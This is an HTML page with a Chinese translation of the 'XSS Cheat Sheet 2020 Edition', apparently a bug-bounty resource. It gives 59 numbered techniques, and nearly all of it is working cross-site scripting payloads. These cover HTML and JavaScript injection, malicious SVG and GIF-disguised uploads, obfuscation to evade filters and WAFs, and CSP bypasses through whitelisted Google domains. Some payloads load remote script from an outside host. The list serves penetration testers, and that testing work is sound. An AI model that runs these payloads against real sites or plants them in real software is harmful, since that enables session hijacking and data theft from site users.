@@ -1,0 +1,769 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>xss漏洞模糊测试payload的最佳集合 2020版</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>xss漏洞模糊测试payload的最佳集合 2020版</h1>
+
+<div class="meta">
+
+作者：Hero_answer
+
+<br>
+
+发布时间：2020-05-15 21:13:56
+
+<br>
+
+浏览：10840
+
+&nbsp;&nbsp;
+
+评论：63
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">xss漏洞模糊测试payload的最佳集合 2020版</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-05-15 21:13:56</span>
+<span class="meta_comments"><a href="articles-56412.html#comments">63</a></span>
+                        <span class="meta_author"><a href="members-profile-12389.html" title="Hero_answer" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Hero_answer</a></span>
+                        <span class="meta_eyes">10840</span>
+                        <span class="meta_thumbs_up">11</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>XSS_Cheat_Sheet_2020_Edition</h1>
+<h2>简介</h2>
+<p>白帽赏金平台xss漏洞模糊测试有效载荷的最佳集合 2020版 &lt;br&gt;
+该备忘清单可用于漏洞猎人，安全分析，渗透测试人员，根据应用的实际情况,测试不同的payload，并观察响应内容，查找web应用的跨站点脚本漏洞，共计100+条xss漏洞测试小技巧 &lt;br&gt;
+本备忘录翻译自国外的<code>XSS_Cheat_Sheet_2020_Edition.pdf</code>议题，源文件可在本项目内直接下载 &lt;br&gt;
+整理完毕的测试payload清单文件为:<code>xss_payload_list.txt</code> &lt;br&gt;
+整理不易，少侠，留个小星星再走吧 (ฅ&gt;ω&lt;*ฅ)～
+github项目地址:
+<a href="https://github.com/heroanswer/XSS_Cheat_Sheet_2020_Edition" target="_blank">https://github.com/heroanswer/XSS_Cheat_Sheet_2020_Edition</a></p>
+<h2>摘要</h2>
+<p><strong>1.基本</strong> &lt;br&gt;
+<strong>2.高级</strong> &lt;br&gt;
+<strong>3.绕过</strong> &lt;br&gt;
+<strong>4.利用</strong> &lt;br&gt;
+<strong>5.额外</strong> &lt;br&gt;
+<strong>6.枚举</strong> &lt;br&gt;</p>
+<h2>内容</h2>
+<p><strong>1.HTML Injection （代码注入）</strong> &lt;br&gt;
+当输入的payload，被插入到HTML标签或外部标签的属性值内时，则使用下面的方法进行测试，如果输入的内容被插入到了HTML注释，则在payload之前添加"-&gt;"</p>
+<pre><code>&lt;svg onload=alert(1)&gt;
+"&gt;&lt;svg onload=alert(1)&gt;</code></pre>
+<p><strong>2.HTML Injection – Tag Block Breakout（HTML注入–标签闭合）</strong> &lt;br&gt;
+当输入的payload，被插入到以下标签的内部时，使用以下标签：&lt;br&gt;
+<code>&lt;title&gt; &lt;style&gt; &lt;script&gt; &lt;textarea&gt; &lt;noscript&gt; &lt;pre&gt; &lt;xmp&gt; &lt;iframe&gt;</code> （<code>&lt;/tag&gt;</code>为相应的html标签）。</p>
+<pre><code>&lt;/tag&gt;&lt;svg onload=alert(1)&gt;
+"&gt;&lt;/tag&gt;&lt;svg onload=alert(1)&gt;</code></pre>
+<p><strong>3.HTML Injection - Inline （HTML注入-内联标签）</strong> &lt;br&gt;
+当输入的payload，被插入到HTML标签的属性值内，但该标签不能以大于号（<code>&gt;</code>）进行闭合。&lt;br&gt;</p>
+<pre><code>"onmouseover=alert(1) //
+"autofocus onfocus=alert(1) //</code></pre>
+<p><strong>4.HTML Injection - Source（HTML注入-源）</strong> &lt;br&gt;
+当输入的payload，被作为以下HTML标签属性的值使用时：<code>href</code>，<code>src</code>，<code>data</code>或<code>action</code>。payload中的<code>src</code>属性值可以是一个URL或者<code>"data:,alert(1)"</code>。</p>
+<pre><code>javascript:alert(1)</code></pre>
+<p><strong>5.Javascript Injection (javascript注入)</strong> &lt;br&gt;
+当输入的payload，被插入到javascript标签块中的字符串定界值中时使用。</p>
+<pre><code>'-alert(1)-'
+'/alert(1)//</code></pre>
+<p><strong>6.Javascript Injection - Escape Bypass (javascript注入-绕过)</strong> &lt;br&gt;
+当输入的payload，被插入到javascript标签块字符串定界值中，但具有单引号，可以尝试使用反斜杠注释进行绕过。</p>
+<pre><code>\'/alert(1)//</code></pre>
+<p><strong>7.Javascript Injection – Script Breakout (javascript注入-脚本突破)</strong> &lt;br&gt;
+当输入的payload，被插入到javascript标签块中的任何位置时使用。</p>
+<pre><code>&lt;/script&gt;&lt;svg onload=alert(1)&gt;</code></pre>
+<p><strong>8.Javascript Injection - Logical Block (javscript注入-逻辑代码块)</strong> &lt;br&gt;
+当输入的payload，被插入到javascript标签块时，使用第一个或第二个payload，该值如果位于字符串分隔值或在单个逻辑代码块（如函数或条件（<code>if，else</code>，等等中）。 如果需要引用转义反斜杠，请使用第3个payload。</p>
+<pre><code>'}alert(1);{'
+'}alert(1)%0A{'
+\'}alert(1);{//</code></pre>
+<p><strong>9.Javascript Injection - Quoteless (javscript注入-无变量名)</strong> &lt;br&gt;</p>
+<p>当输入的payload在同一行javascript代码中有多次反射时使用。&lt;br&gt;
+第一个payload适用于简单的javascript变量，第二个payload适用于非嵌套的javascript对象。 &lt;br&gt;</p>
+<pre><code>/alert(1)//\
+/alert(1)}//\</code></pre>
+<p><strong>10.Javascript Context - Placeholder Injection in Template Literal (javascript注入-模板文字中的占位符注入)</strong> &lt;br&gt;
+当输入的payload被插入到反引号<code>（``）</code>分隔的字符串内或模板引擎中时使用。&lt;br&gt;</p>
+<pre><code>${alert(1)}</code></pre>
+<p><strong>11.Multi Reflection HTML Injection - Double Reflection (Single Input) (HTML注入多重反射-双重反射（单输入）)</strong> &lt;br&gt;
+payload用于利用同一页面上的多次反射。&lt;br&gt;</p>
+<pre><code>'onload=alert(1)&gt;&lt;svg/1='
+'&gt;alert(1)&lt;/script&gt;&lt;script/1='
+*/alert(1)&lt;/script&gt;&lt;script&gt;/*</code></pre>
+<p><strong>12.Multi Reflection i HTML Injection - Triple Reflection (Single Input) (HTML注入多重反射-三次反射（单输入）)</strong> &lt;br&gt;
+payload用于利用同一页面上的多次反射。&lt;br&gt;</p>
+<pre><code>*/alert(1)"&gt;'onload="/*&lt;svg/1='
+`-alert(1)"&gt;'onload="`&lt;svg/1='
+*/&lt;/script&gt;'&gt;alert(1)/*&lt;script/1='</code></pre>
+<p><strong>13.Multi Input Reflections HTML Injection - Double &amp; Triple (HTML注入多输入反射-两次和三次)</strong> &lt;br&gt;
+payload用于利用同一页面上的多个输入反射。在<code>HPP</code>（HTTP参数污染）其中存在重复参数的反射。 第三个payload利用相同参数的逗号分隔进行反射。&lt;br&gt;</p>
+<pre><code>p=&lt;svg/1='&amp;q='onload=alert(1)&gt;
+p=&lt;svg 1='&amp;q='onload='/*&amp;r=*/alert(1)'&gt;
+q=&lt;script/&amp;q=/src=data:&amp;q=alert(1)&gt;</code></pre>
+<p><strong>14.File Upload Injection – Filename (文件上传注入-文件名)</strong> &lt;br&gt;
+payload用于用户上传的文件名返回在目标页面的某处时使用。</p>
+<pre><code>"&gt;&lt;svg onload=alert(1)&gt;.gif</code></pre>
+<p><strong>15.File Upload Injection – Metadata (文件上传注入-元数据)</strong> &lt;br&gt;
+payload用于，当上传文件的元数据返回在目标页面中的某处时使用。 它可以使用命令行<code>exiftool</code>（"$"是终端提示），并且可以设置任何元数据字段。</p>
+<pre><code>$ exiftool -Artist='"&gt;&lt;svg onload=alert(1)&gt;' xss.jpeg</code></pre>
+<p><strong>16.File Upload Injection – SVG File (文件上传注入-SVG文件)</strong> &lt;br&gt;
+上传图像文件时，用于在目标上创建存储的XSS payload。 将以下内容另存为<code>"xss.svg"</code>文件 &lt;br&gt;</p>
+<pre><code>&lt;svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"/&gt;</code></pre>
+<p><strong>17.DOM Insert Injection (DOM 注入)</strong> &lt;br&gt;
+当注入的payload作为有效标记插入DOM中，而不是反映在源代码中时，用于测试XSS。&lt;br&gt;
+它适用于html标签和其他payload无效的情况下使用。&lt;br&gt;</p>
+<pre><code>&lt;img src=1 onerror=alert(1)&gt;
+&lt;iframe src=javascript:alert(1)&gt;
+&lt;details open ontoggle=alert(1)&gt;
+&lt;svg&gt;&lt;svg onload=alert(1)&gt;</code></pre>
+<p><strong>18.DOM Insert Injection – Resource Request (DOM 注入-资源请求)</strong> &lt;br&gt;
+当网站调用本地的javascript代码发送请求，并且将请求的结果插入到页面中时，如果攻击者可以控制该URL。则可以使用以下payload进行测试 &lt;br&gt;</p>
+<pre><code>data:text/html,&lt;img src=1 onerror=alert(1)&gt;
+data:text/html,&lt;iframe src=javascript:alert(1)&gt;</code></pre>
+<p><strong>19.PHP Self URL Injection (PHP self URL注入)</strong> &lt;br&gt;
+当网站服务器端PHP代码，将当前URL当作HTML表单属性值进行获取。payload在斜杠<code>（/）</code>在php扩展名和查询部分的开始<code>（？）</code>之间插入。&lt;br&gt;</p>
+<pre><code>https://brutelogic.com.br/xss.php/"&gt;&lt;svg onload=alert(1)&gt;?a=reader</code></pre>
+<p><strong>20.Markdown Vector (Markdown 组件测试)</strong>  &lt;br&gt;
+在网站允许某些markdown标记，比如：输入的文本框，注释部分等中使用payload。点击触发。&lt;br&gt;</p>
+<pre><code>[clickme](javascript:alert`1`)</code></pre>
+<p><strong>21.Script Injection - No Closing Tag (脚本注入-没有结束标记)</strong> &lt;br&gt;
+payload在反射后的javascript代码中有结束脚本标签（<code>&lt;/script&gt;</code>）时使用。 &lt;br&gt;</p>
+<pre><code>&lt;script src=data:,alert(1)&gt;
+&lt;script src=//brutelogic.com.br/1.js&gt;</code></pre>
+<p><strong>22.Javascript postMessage() DOM Injection (with Iframe) (Javascript postMessage() DOM注入（带有Iframe）)</strong> &lt;br&gt;
+在<code>JavaScript</code>代码中有<code>"message"</code>事件监听器(如<code>"window.addEventListener('message',...)"</code>)时使用该payload，并且服务器端没有检查来源。 如果能够对目标进行请求伪造（根据<code>http</code>请求 <code>X-Frame Options</code>标头）。 则另存一个<code>HTML</code>文件（或者使用<code>data:text/html</code>，以提供<code>TARGET_URL和INJECTION（xss payload）</code>进行测试。&lt;br&gt;</p>
+<pre><code>&lt;iframe src=TARGET_URL onload="frames[0].postMessage('INJECTION','*')"&gt;</code></pre>
+<p><strong>23.XML-Based XSS (基于XML的XSS)</strong> &lt;br&gt;
+该payload用于在<code>XML</code>页面(内容类型为<code>text/xml或application/xml</code>）中进行测试。如果输入点位于注释部分，则在payload前添加"-&gt;"；如果输入位于CDATA部分，则将"-&gt;"添加payload。&lt;br&gt;</p>
+<pre><code>&lt;x:script xmlns:x="http://www.w3.org/1999/xhtml"&gt;alert(1)&lt;/x:script&gt;
+&lt;x:script xmlns:x="http://www.w3.org/1999/xhtml" src="//brutelogic.com.br/1.js"/&gt;</code></pre>
+<p><strong>24.AngularJS Injections (v1.6 and up) (AngularJS注入(v1.6及更高版本))。</strong> &lt;br&gt;
+第一个payload用于在页面中，带有ng-app指令的HTML块中进行测试。&lt;br&gt;
+第二个payload用于创建自己的<code>AngularJS</code>库时使用。&lt;br&gt;</p>
+<pre><code>{{$new.constructor('alert(1)')()}}
+&lt;x ng-app&gt;{{$new.constructor('alert(1)')()}}</code></pre>
+<p><strong>25.Onscroll Universal Vector (通用Onscroll事件 测试payload)</strong> &lt;br&gt;
+使用onscroll事件处理web应用时，用户无需交互即可触发XSS漏洞。它与<code>address, blockquote, body, center, dir, div, dl, dt, form, li, menu, ol, p, pre, ul,和h1到h6</code>HTML标签一起使用。 &lt;br&gt;</p>
+<pre><code>&lt;p style=overflow:auto;font-size:999px onscroll=alert(1)&gt;AAA&lt;x/id=y&gt;&lt;/p&gt;#y</code></pre>
+<p><strong>26.Type Juggling (类型戏法)</strong> &lt;br&gt;
+该payload用于在web应用不够严格对比匹配数字的"if"条件中使用。&lt;br&gt;</p>
+<pre><code>1&lt;svg onload=alert(1)&gt;
+1"&gt;&lt;svg onload=alert(1)&gt;</code></pre>
+<p><strong>27.XSS in SSI (SSI中的XSS漏洞)</strong> &lt;br&gt;
+该payload在服务器端包含<code>（SSI）</code>注入时使用。&lt;br&gt;</p>
+<pre><code>&lt;&lt;!--%23set var="x" value="svg onload=alert(1)"--&gt;&lt;!--%23echo var="x"--&gt;&gt;</code></pre>
+<p><strong>28.SQLi Error-Based XSS (基于sql显注的XSS)</strong> &lt;br&gt;
+该payload在可以触发SQL错误消息（带引号或反斜杠）的功能点中进行测试。&lt;br&gt;</p>
+<pre><code>'1&lt;svg onload=alert(1)&gt;
+&lt;svg onload=alert(1)&gt;\</code></pre>
+<p><strong>29.Injection in JSP Path (JSP路径中的xss注入)</strong> &lt;br&gt;
+该payload可以在基于JSP的程序，测试应用的路径中使用。&lt;br&gt;</p>
+<pre><code>//DOMAIN/PATH/;&lt;svg onload=alert(1)&gt;
+//DOMAIN/PATH/;"&gt;&lt;svg onload=alert(1)&gt;</code></pre>
+<p><strong>30.JS Injection - ReferenceError Fix (javascript注入-修复ReferenceError错误)</strong> &lt;br&gt;
+该payload用于修复一些javascript代码的语法。 通过查看浏览器开发人员工具（F12）中的"控制台"选项卡，是否有相应的<code>ReferenceError</code>，并相应地替换变量和函数名称进行测试。&lt;br&gt;</p>
+<pre><code>';alert(1);var myObj='
+';alert(1);function myFunc(){}'</code></pre>
+<p><strong>31.Bootstrap Vector (up to v3.4.0) (Bootstrap最新版xss测试)</strong> &lt;br&gt;
+该payload用于web应用调用<code>bootstrap</code>库时进行测试。 <code>href</code>值的任何<code>char</code>都可以进行HTML编码，只需单击页面中的任意位置即可触发，并且绕过<code>Webkit Auditor</code>过滤器。 &lt;br&gt;</p>
+<pre><code>&lt;html data-toggle=tab href="&lt;img src=x onerror=alert(1)&gt;"&gt;</code></pre>
+<p><strong>32.Browser Notification (浏览器通知)</strong> &lt;br&gt;
+以下payload用作<code>alert()</code>，<code>prompt()</code>和<code>confirm()</code>函数的替代方法。 如果用户已经触发第一个payload，就可以使用第二个payload进行测试。&lt;br&gt;</p>
+<pre><code>Notification.requestPermission(x=&gt;{new(Notification)(1)})
+new(Notification)(1)</code></pre>
+<p><strong>33.XSS in HTTP Header - Cached (HTTP请求头中-缓存xss)</strong> &lt;br&gt;
+该payload用于使用<code>MISS-MISS-HIT</code>缓存方案（如果服务器端开启）在应用程序中测试存储XSS。 将XSS标签替换为相应的payload，并将<code>TARGET</code>替换为虚拟字符串， 触发相同的请求3次，以避免页面的实际缓存信息。&lt;br&gt;</p>
+<pre><code>$ curl -H "Vulnerable_Header: &lt;XSS&gt;" TARGET/?dummy_string</code></pre>
+<p><strong>34.Mixed Case（大小写混合）</strong> &lt;br&gt;
+该payload用于绕过区分大小写的xss过滤器。&lt;br&gt;</p>
+<pre><code>&lt;Svg OnLoad=alert(1)&gt;
+&lt;Script&gt;alert(1)&lt;/Script&gt;</code></pre>
+<p><strong>35.Unclosed Tags（未闭合标签）</strong> &lt;br&gt;
+该payload在HTML注入中使用，可避免同时存在小于<code>（&lt;）</code>和大于<code>（&gt;）</code>符号的情况。&lt;br&gt;</p>
+<pre><code>&lt;svg onload=alert(1)//
+&lt;svg onload="alert(1)"</code></pre>
+<p><strong>36.Uppercase XSS (大写 XSS)</strong> &lt;br&gt;
+当web应用以大写形式返回用户的输入时使用该payload。 URL中将<code>"＆"</code>替换为<code>"％26"</code>，将"＃"替换为<code>"％23"</code>。&lt;br&gt;</p>
+<pre><code>&lt;SVG ONLOAD=&amp;#97&amp;#108&amp;#101&amp;#114&amp;#116(1)&gt;
+&lt;SCRIPT SRC=//BRUTELOGIC.COM.BR/1&gt;&lt;/SCRIPT&gt;</code></pre>
+<p><strong>37.Extra Content for Script Tags (脚本标签的额外内容)</strong> &lt;br&gt;
+当web应用过滤器查找带有某些变体的<code>"&lt;script&gt;"</code>或<code>"&lt;script src = ..."</code>但不检查其他属性时使用该payload。&lt;br&gt;</p>
+<pre><code>&lt;script/x&gt;alert(1)&lt;/script&gt;  </code></pre>
+<p><strong>38.Double Encoded XSS (双重编码的XSS)</strong> &lt;br&gt;
+当web应用程序对用户输入的内容执行双重解码时使用该payload。&lt;br&gt;</p>
+<pre><code>%253Csvg%2520o%256Eload%253Dalert%25281%2529%253E
+%2522%253E%253Csvg%2520o%256Eload%253Dalert%25281%2529%253E</code></pre>
+<p><strong>39.Alert without Parentheses (Strings Only) (没有括号的弹窗（仅字符串）)</strong> &lt;br&gt;
+当web应用不允许使用括号并且常规的alert可以使用时，可在HTML向量或javascript注入payload进行使用。 &lt;br&gt;</p>
+<pre><code>alert`1`</code></pre>
+<p><strong>40.Alert without Parentheses (不带括号的弹窗)</strong> &lt;br&gt;
+当web应用不允许使用括号并且PoC需要返回任意目标信息时，可在HTML标签或javascript注入该payload中使用。 &lt;br&gt;</p>
+<pre><code>setTimeout`alert\x28document.domain\x29`
+setInterval`alert\x28document.domain\x29`</code></pre>
+<p><strong>41.Alert without Parentheses – HTML Entities (不带括号的弹窗– HTML实体)</strong> &lt;br&gt;
+当前的payload只能在HTML代码注入中使用，当web应用不允许使用括号时。 在URL中将<code>"＆"</code>替换为<code>"％26"</code>，将<code>"＃"</code>替换为<code>"％23"</code>。 &lt;br&gt;</p>
+<pre><code>&lt;svg onload=alert&amp;lpar;1&amp;rpar;&gt;
+&lt;svg onload=alert&amp;#40;1&amp;#41&gt;</code></pre>
+<p><strong>42.Alert without Alphabetic Chars (不带字母字符的弹窗)</strong> &lt;br&gt;
+当前web应用不允许使用字母字符时使用该payload。以下是<code>alert(1)</code>的payload &lt;br&gt;</p>
+<pre><code>[]['\146\151\154\164\145\162']['\143\157\156\163\164\162\165\143\164\157\162']
+('\141\154\145\162\164\50\61\51')()</code></pre>
+<p><strong>43.Alert Obfuscation (弹窗混淆)</strong> &lt;br&gt;
+以下payload用于欺骗基于正则表达式（<code>regex</code>）的过滤器。 可以将其与以前的绕过方法结合使用。 根据上下文，最短的选项<code>"top"</code>也可以替换为<code>"window"</code>，<code>"parent"</code>，<code>"self"或者"this"</code> &lt;br&gt;</p>
+<pre><code>(alert)(1)
+a=alert,a(1)
+[1].find(alert)
+top["al"+"ert"](1)
+top[/al/.source+/ert/.source](1)
+al\u0065rt(1)
+top['al\145rt'](1)
+top[8680439..toString(30)](1)</code></pre>
+<p><strong>44.Alert Alternative – Write &amp; Writeln (弹窗代替方案-Write &amp; Writeln)</strong> &lt;br&gt;
+以下payload用作弹窗函数:<code>alert</code>，<code>prompt</code>,<code>confirm</code>的替代方法。 如果在HTML标签块中则可以直接使用，但如果是javascript注入，则需要完整的<code>"document.write"</code>形式。 URL中将"＆"替换为"％26"，将<code>"＃"</code>替换为<code>"％23"</code>。 可以用<code>writeln</code>代替<code>Write</code>。 &lt;br&gt;</p>
+<pre><code>write`XSSed!`
+write`&lt;img/src/o&amp;#78error=alert&amp;lpar;1)&gt;`
+write('\74img/src/o\156error\75alert\501\51\76')</code></pre>
+<p><strong>45.Alert Alternative – Open Pseudo-Protocol (弹窗代替方案-使用伪协议打开)</strong> &lt;br&gt;
+以下payload用作弹窗函数:<code>alert</code>，<code>prompt</code>,<code>confirm</code>的替代方法。 以上技巧也适用于此。 但只有第二个payload可以在基于<code>Chromium</code>的浏览器中触发，并且需要<code>&lt;iframe name = 0&gt;</code>。&lt;br&gt;</p>
+<pre><code>top.open`javas\cript:al\ert\x281\x29`
+top.open`javas\cript:al\ert\x281\x29${0}0`</code></pre>
+<p><strong>46.Alert Alternative - Eval + URL (弹窗代替方案-eval+url)</strong> &lt;br&gt;
+以下payload用作弹窗函数:<code>alert</code>，<code>prompt</code>,<code>confirm</code>的替代方法。第一个payload是原始形式，第二个payload是eval，它使用payload的id属性值替换<code>eval</code>。&lt;br&gt; URL必须采用以下方式:在PHP扩展后的URL路径中或URL的片段中。 加号<code>（+）</code>必须用URL进行编码。&lt;br&gt;</p>
+<pre><code>&lt;svg onload=eval(" ' "+URL)&gt;
+&lt;svg id=eval onload=top[id](" ' "+URL)&gt;</code></pre>
+<p>PoC URL必须包含以下之一： &lt;br&gt;</p>
+<pre><code>=&gt; FILE.php/'/alert(1)//?...
+=&gt; #'/alert(1)</code></pre>
+<p><strong>47.Alert Alternative - Eval + URL with Template Literal (弹窗代替方案-带有模板文字的Eval + URL)</strong> &lt;br&gt;</p>
+<pre><code>${alert(1)}&lt;svg onload=eval('`//'+URL)&gt;</code></pre>
+<p><strong>48.HTML Injection - Inline Alternative (HTML注入-内联替代)</strong> &lt;br&gt;
+以下payload用于绕过黑名单。&lt;br&gt;</p>
+<pre><code>"onpointerover=alert(1) //
+"autofocus onfocusin=alert(1) //</code></pre>
+<p><strong>49.Strip-Tags Based Bypass (基于去除标签的绕过)</strong> &lt;br&gt;
+以下payload用于,当过滤器<code>filter</code>去掉<code>&lt;and&gt;</code>标签字符之间的任何内容时进行测试，如PHP的<code>strip_tags()</code>功能,但仅限内联注入 &lt;br&gt;</p>
+<pre><code>"o&lt;x&gt;nmouseover=alert&lt;x&gt;(1)//
+"autof&lt;x&gt;ocus o&lt;x&gt;nfocus=alert&lt;x&gt;(1)//</code></pre>
+<p><strong>50.File Upload Injection – HTML/js GIF Disguise (文件上传注入- HTML/js GIF伪装)</strong> &lt;br&gt;
+以下payload用于通过文件上传绕过CSP限制。将下面的所有内容保存为<code>"xss.gif"</code>或<code>"xss.js"</code>（用于严格的MIME检查）。这是PHP的<code>image/gif</code>文件,它可以通过<code>&lt;link rel=import href=xss.gif&gt;</code>（也称为"xss.js"）或<code>&lt;script src=xss.js&gt;&lt;/script&gt;</code>导入到目标web应用。&lt;br&gt;</p>
+<pre><code>GIF89a=//&lt;script&gt;
+alert(1)//&lt;/script&gt;;</code></pre>
+<p><strong>51.Jump to URL Fragment (url分段跳转)</strong> &lt;br&gt;
+例如，当我们需要在payload中隐藏一些会触发<code>WAF</code>的关键字符,可以在URL片段<code>（#）</code>之后使用各自的payload进行绕过。&lt;br&gt;</p>
+<pre><code>eval(URL.slice(-8)) #alert(1)
+eval(location.hash.slice(1)) #alert(1)
+document.write(decodeURI(location.hash)) #&lt;img/src/onerror=alert(1)&gt;</code></pre>
+<p><strong>52.Second Order XSS Injection (二阶XSS注入)</strong> &lt;br&gt;
+当我们的输入的内容将会被使用两次时，例如存储在数据库中，然后进行检索以供后面使用或插入到DOM中时,使用以下的payload进行测试 &lt;br&gt;</p>
+<pre><code>&lt;svg/onload&amp;equals;alert(1)&gt;</code></pre>
+<p><strong>53.PHP Spell Checker Bypass (PHP拼写检查绕过)</strong> &lt;br&gt;
+以下payload用于绕过PHP的<code>pspell_new()</code>函数，该函数提供一个字典来尝试猜测用于搜索的输入. &lt;br&gt;</p>
+<pre><code>&lt;scrpt&gt;confirm(1)&lt;/scrpt&gt;</code></pre>
+<p><strong>54.Event Origin Bypass for postMessage() XSS (postMessage()事件源XSS绕过)</strong> &lt;br&gt;
+以下payload用于在目标的<code>javascript</code>代码中可以绕过对源代码的检查时进行测试，将允许的源代码检查的参数,用于发送payload攻击域的子域。在本地主机上使用<code>CrossPwn</code>脚本作为示例（在附加部分中进行提供）。&lt;br&gt;</p>
+<pre><code>http://facebook.com.localhost/crosspwn.html?target=//brutelogic.com.br/tests/
+status.html&amp;msg=&lt;script&gt;alert(1)&lt;/script&gt;</code></pre>
+<p><strong>55.CSP Bypass (for Whitelisted Google Domains) (CSP 绕过(通过谷歌白名单域名))</strong> &lt;br&gt;
+以下payload用于,当存在允许这些白名单域执行<code>CSP</code>（内容安全策略）时使用。&lt;br&gt;</p>
+<pre><code>&lt;script src=//www.google.com/complete/search?client=chrome%26jsonp=alert(1)&gt;
+&lt;/script&gt;
+&lt;script src=//www.googleapis.com/customsearch/v1?callback=alert(1)&gt;&lt;/script&gt;
+&lt;script src=//ajax.googleapis.com/ajax/libs/angularjs/1.6.0/angular.min.js&gt;
+&lt;/script&gt;&lt;x ng-app ng-csp&gt;{{$new.constructor('alert(1)')()}}</code></pre>
+<p><strong>56.SVG Vectors with Event Handlers (带有事件处理程序的SVG向量)</strong> &lt;br&gt;
+以下payload它可以在<code>Firefox上</code>触发，但是通过在<code>&lt;set&gt;</code>中添加<code>attributename=x</code>参数也可以在<code>Chromium</code>中工作。用于黑名单绕过,<code>"Set"</code>也可以替换为<code>"animate"</code>。&lt;br&gt;</p>
+<pre><code>&lt;svg&gt;&lt;set onbegin=alert(1)&gt;
+&lt;svg&gt;&lt;set end=1 onend=alert(1)&gt;</code></pre>
+<p><strong>57.SVG Vectors without Event Handlers (不带事件处理程序的SVG向量)</strong> &lt;br&gt;
+以下payload用于避免过滤器查找事件处理程序或<code>src</code>、<code>data</code>等。进行<code>url</code>编码后的最后一个payload仅适用于<code>Firefox</code> &lt;br&gt;</p>
+<pre><code>&lt;svg&gt;&lt;a&gt;&lt;rect width=99% height=99% /&gt;&lt;animate attributeName=href
+to=javascript:alert(1)&gt;
+&lt;svg&gt;&lt;a&gt;&lt;rect width=99% height=99% /&gt;&lt;animate attributeName=href
+values=javascript:alert(1)&gt;
+&lt;svg&gt;&lt;a&gt;&lt;rect width=99% height=99% /&gt;&lt;animate attributeName=href to=0
+from=javascript:alert(1)&gt;
+&lt;svg&gt;&lt;use xlink:href=data:image/svg
+%2Bxml;base64,PHN2ZyBpZD0ieCIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAv
+c3ZnIiB4bWxuczp4bGluaz0iaHR0cDovL3d3dy53My5vcmcvMTk5OS94bGluayI
+%2BPGVtYmVkIHhtbG5zPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hodG1sIiBzcmM9Imp
+hdmFzY3JpcHQ6YWxlcnQoMSkiLz48L3N2Zz4=%23x&gt;</code></pre>
+<p><strong>58.Vectors without Event Handlers (不带事件处理程序的向量)</strong> &lt;br&gt;
+如果web应用不允许，则payload用作事件处理程序的替代项。如payload本身所述,有些需要用户交互才能触发 &lt;br&gt;</p>
+<pre><code>&lt;script&gt;alert(1)&lt;/script&gt;
+&lt;script src=data:,alert(1)&gt;
+&lt;iframe src=javascript:alert(1)&gt;
+&lt;embed src=javascript:alert(1)&gt;
+&lt;a href=javascript:alert(1)&gt;click
+&lt;math&gt;&lt;brute href=javascript:alert(1)&gt;click
+&lt;form action=javascript:alert(1)&gt;&lt;input type=submit&gt;
+&lt;isindex action=javascript:alert(1) type=submit value=click&gt;
+&lt;form&gt;&lt;button formaction=javascript:alert(1)&gt;click
+&lt;form&gt;&lt;input formaction=javascript:alert(1) type=submit value=click&gt;
+&lt;form&gt;&lt;input formaction=javascript:alert(1) type=image value=click&gt;
+&lt;form&gt;&lt;input formaction=javascript:alert(1) type=image src=SOURCE&gt;
+&lt;isindex formaction=javascript:alert(1) type=submit value=click&gt;
+&lt;object data=javascript:alert(1)&gt;
+&lt;iframe srcdoc=&lt;svg/o&amp;#x6Eload&amp;equals;alert&amp;lpar;1)&gt;&gt;
+&lt;svg&gt;&lt;script xlink:href=data:,alert(1) /&gt;
+&lt;math&gt;&lt;brute xlink:href=javascript:alert(1)&gt;click</code></pre>
+<p><strong>59.Vectors with Agnostic Event Handlers (带有未知事件处理程序的向量)</strong> &lt;br&gt;
+如果web应用不允许使用所有已知的<code>HTML</code>标记名时，请使用以下payload。任何字母字符或字符串都可以用作标签名名来代替<code>"x"</code>。&lt;br&gt;
+如payload本身所述,有些需要用户交互才能触发.&lt;br&gt;</p>
+<pre><code>&lt;x contenteditable onblur=alert(1)&gt;lose focus!
+&lt;x onclick=alert(1)&gt;click this!
+&lt;x oncopy=alert(1)&gt;copy this!
+&lt;x oncontextmenu=alert(1)&gt;right click this!
+&lt;x onauxclick=alert(1)&gt;right click this!
+&lt;x oncut=alert(1)&gt;copy this!
+&lt;x ondblclick=alert(1)&gt;double click this!
+&lt;x ondrag=alert(1)&gt;drag this!
+&lt;x contenteditable onfocus=alert(1)&gt;focus this!
+&lt;x contenteditable oninput=alert(1)&gt;input here!
+&lt;x contenteditable onkeydown=alert(1)&gt;press any key!
+&lt;x contenteditable onkeypress=alert(1)&gt;press any key!
+&lt;x contenteditable onkeyup=alert(1)&gt;press any key!
+&lt;x onmousedown=alert(1)&gt;click this!
+&lt;x onmouseenter=alert(1)&gt;hover this
+&lt;x onmousemove=alert(1)&gt;hover this!
+&lt;x onmouseout=alert(1)&gt;hover this!
+&lt;x onmouseover=alert(1)&gt;hover this!
+&lt;x onmouseup=alert(1)&gt;click this!
+&lt;x contenteditable onpaste=alert(1)&gt;paste here!
+&lt;x onpointercancel=alert(1)&gt;hover this!
+&lt;x onpointerdown=alert(1)&gt;hover this!
+&lt;x onpointerenter=alert(1)&gt;hover this!
+&lt;x onpointerleave=alert(1)&gt;hover this!
+&lt;x onpointermove=alert(1)&gt;hover this!
+&lt;x onpointerout=alert(1)&gt;hover this!
+&lt;x onpointerover=alert(1)&gt;hover this!
+&lt;x onpointerup=alert(1)&gt;hover this!
+&lt;x onpointerrawupdate=alert(1)&gt;hover this!</code></pre>
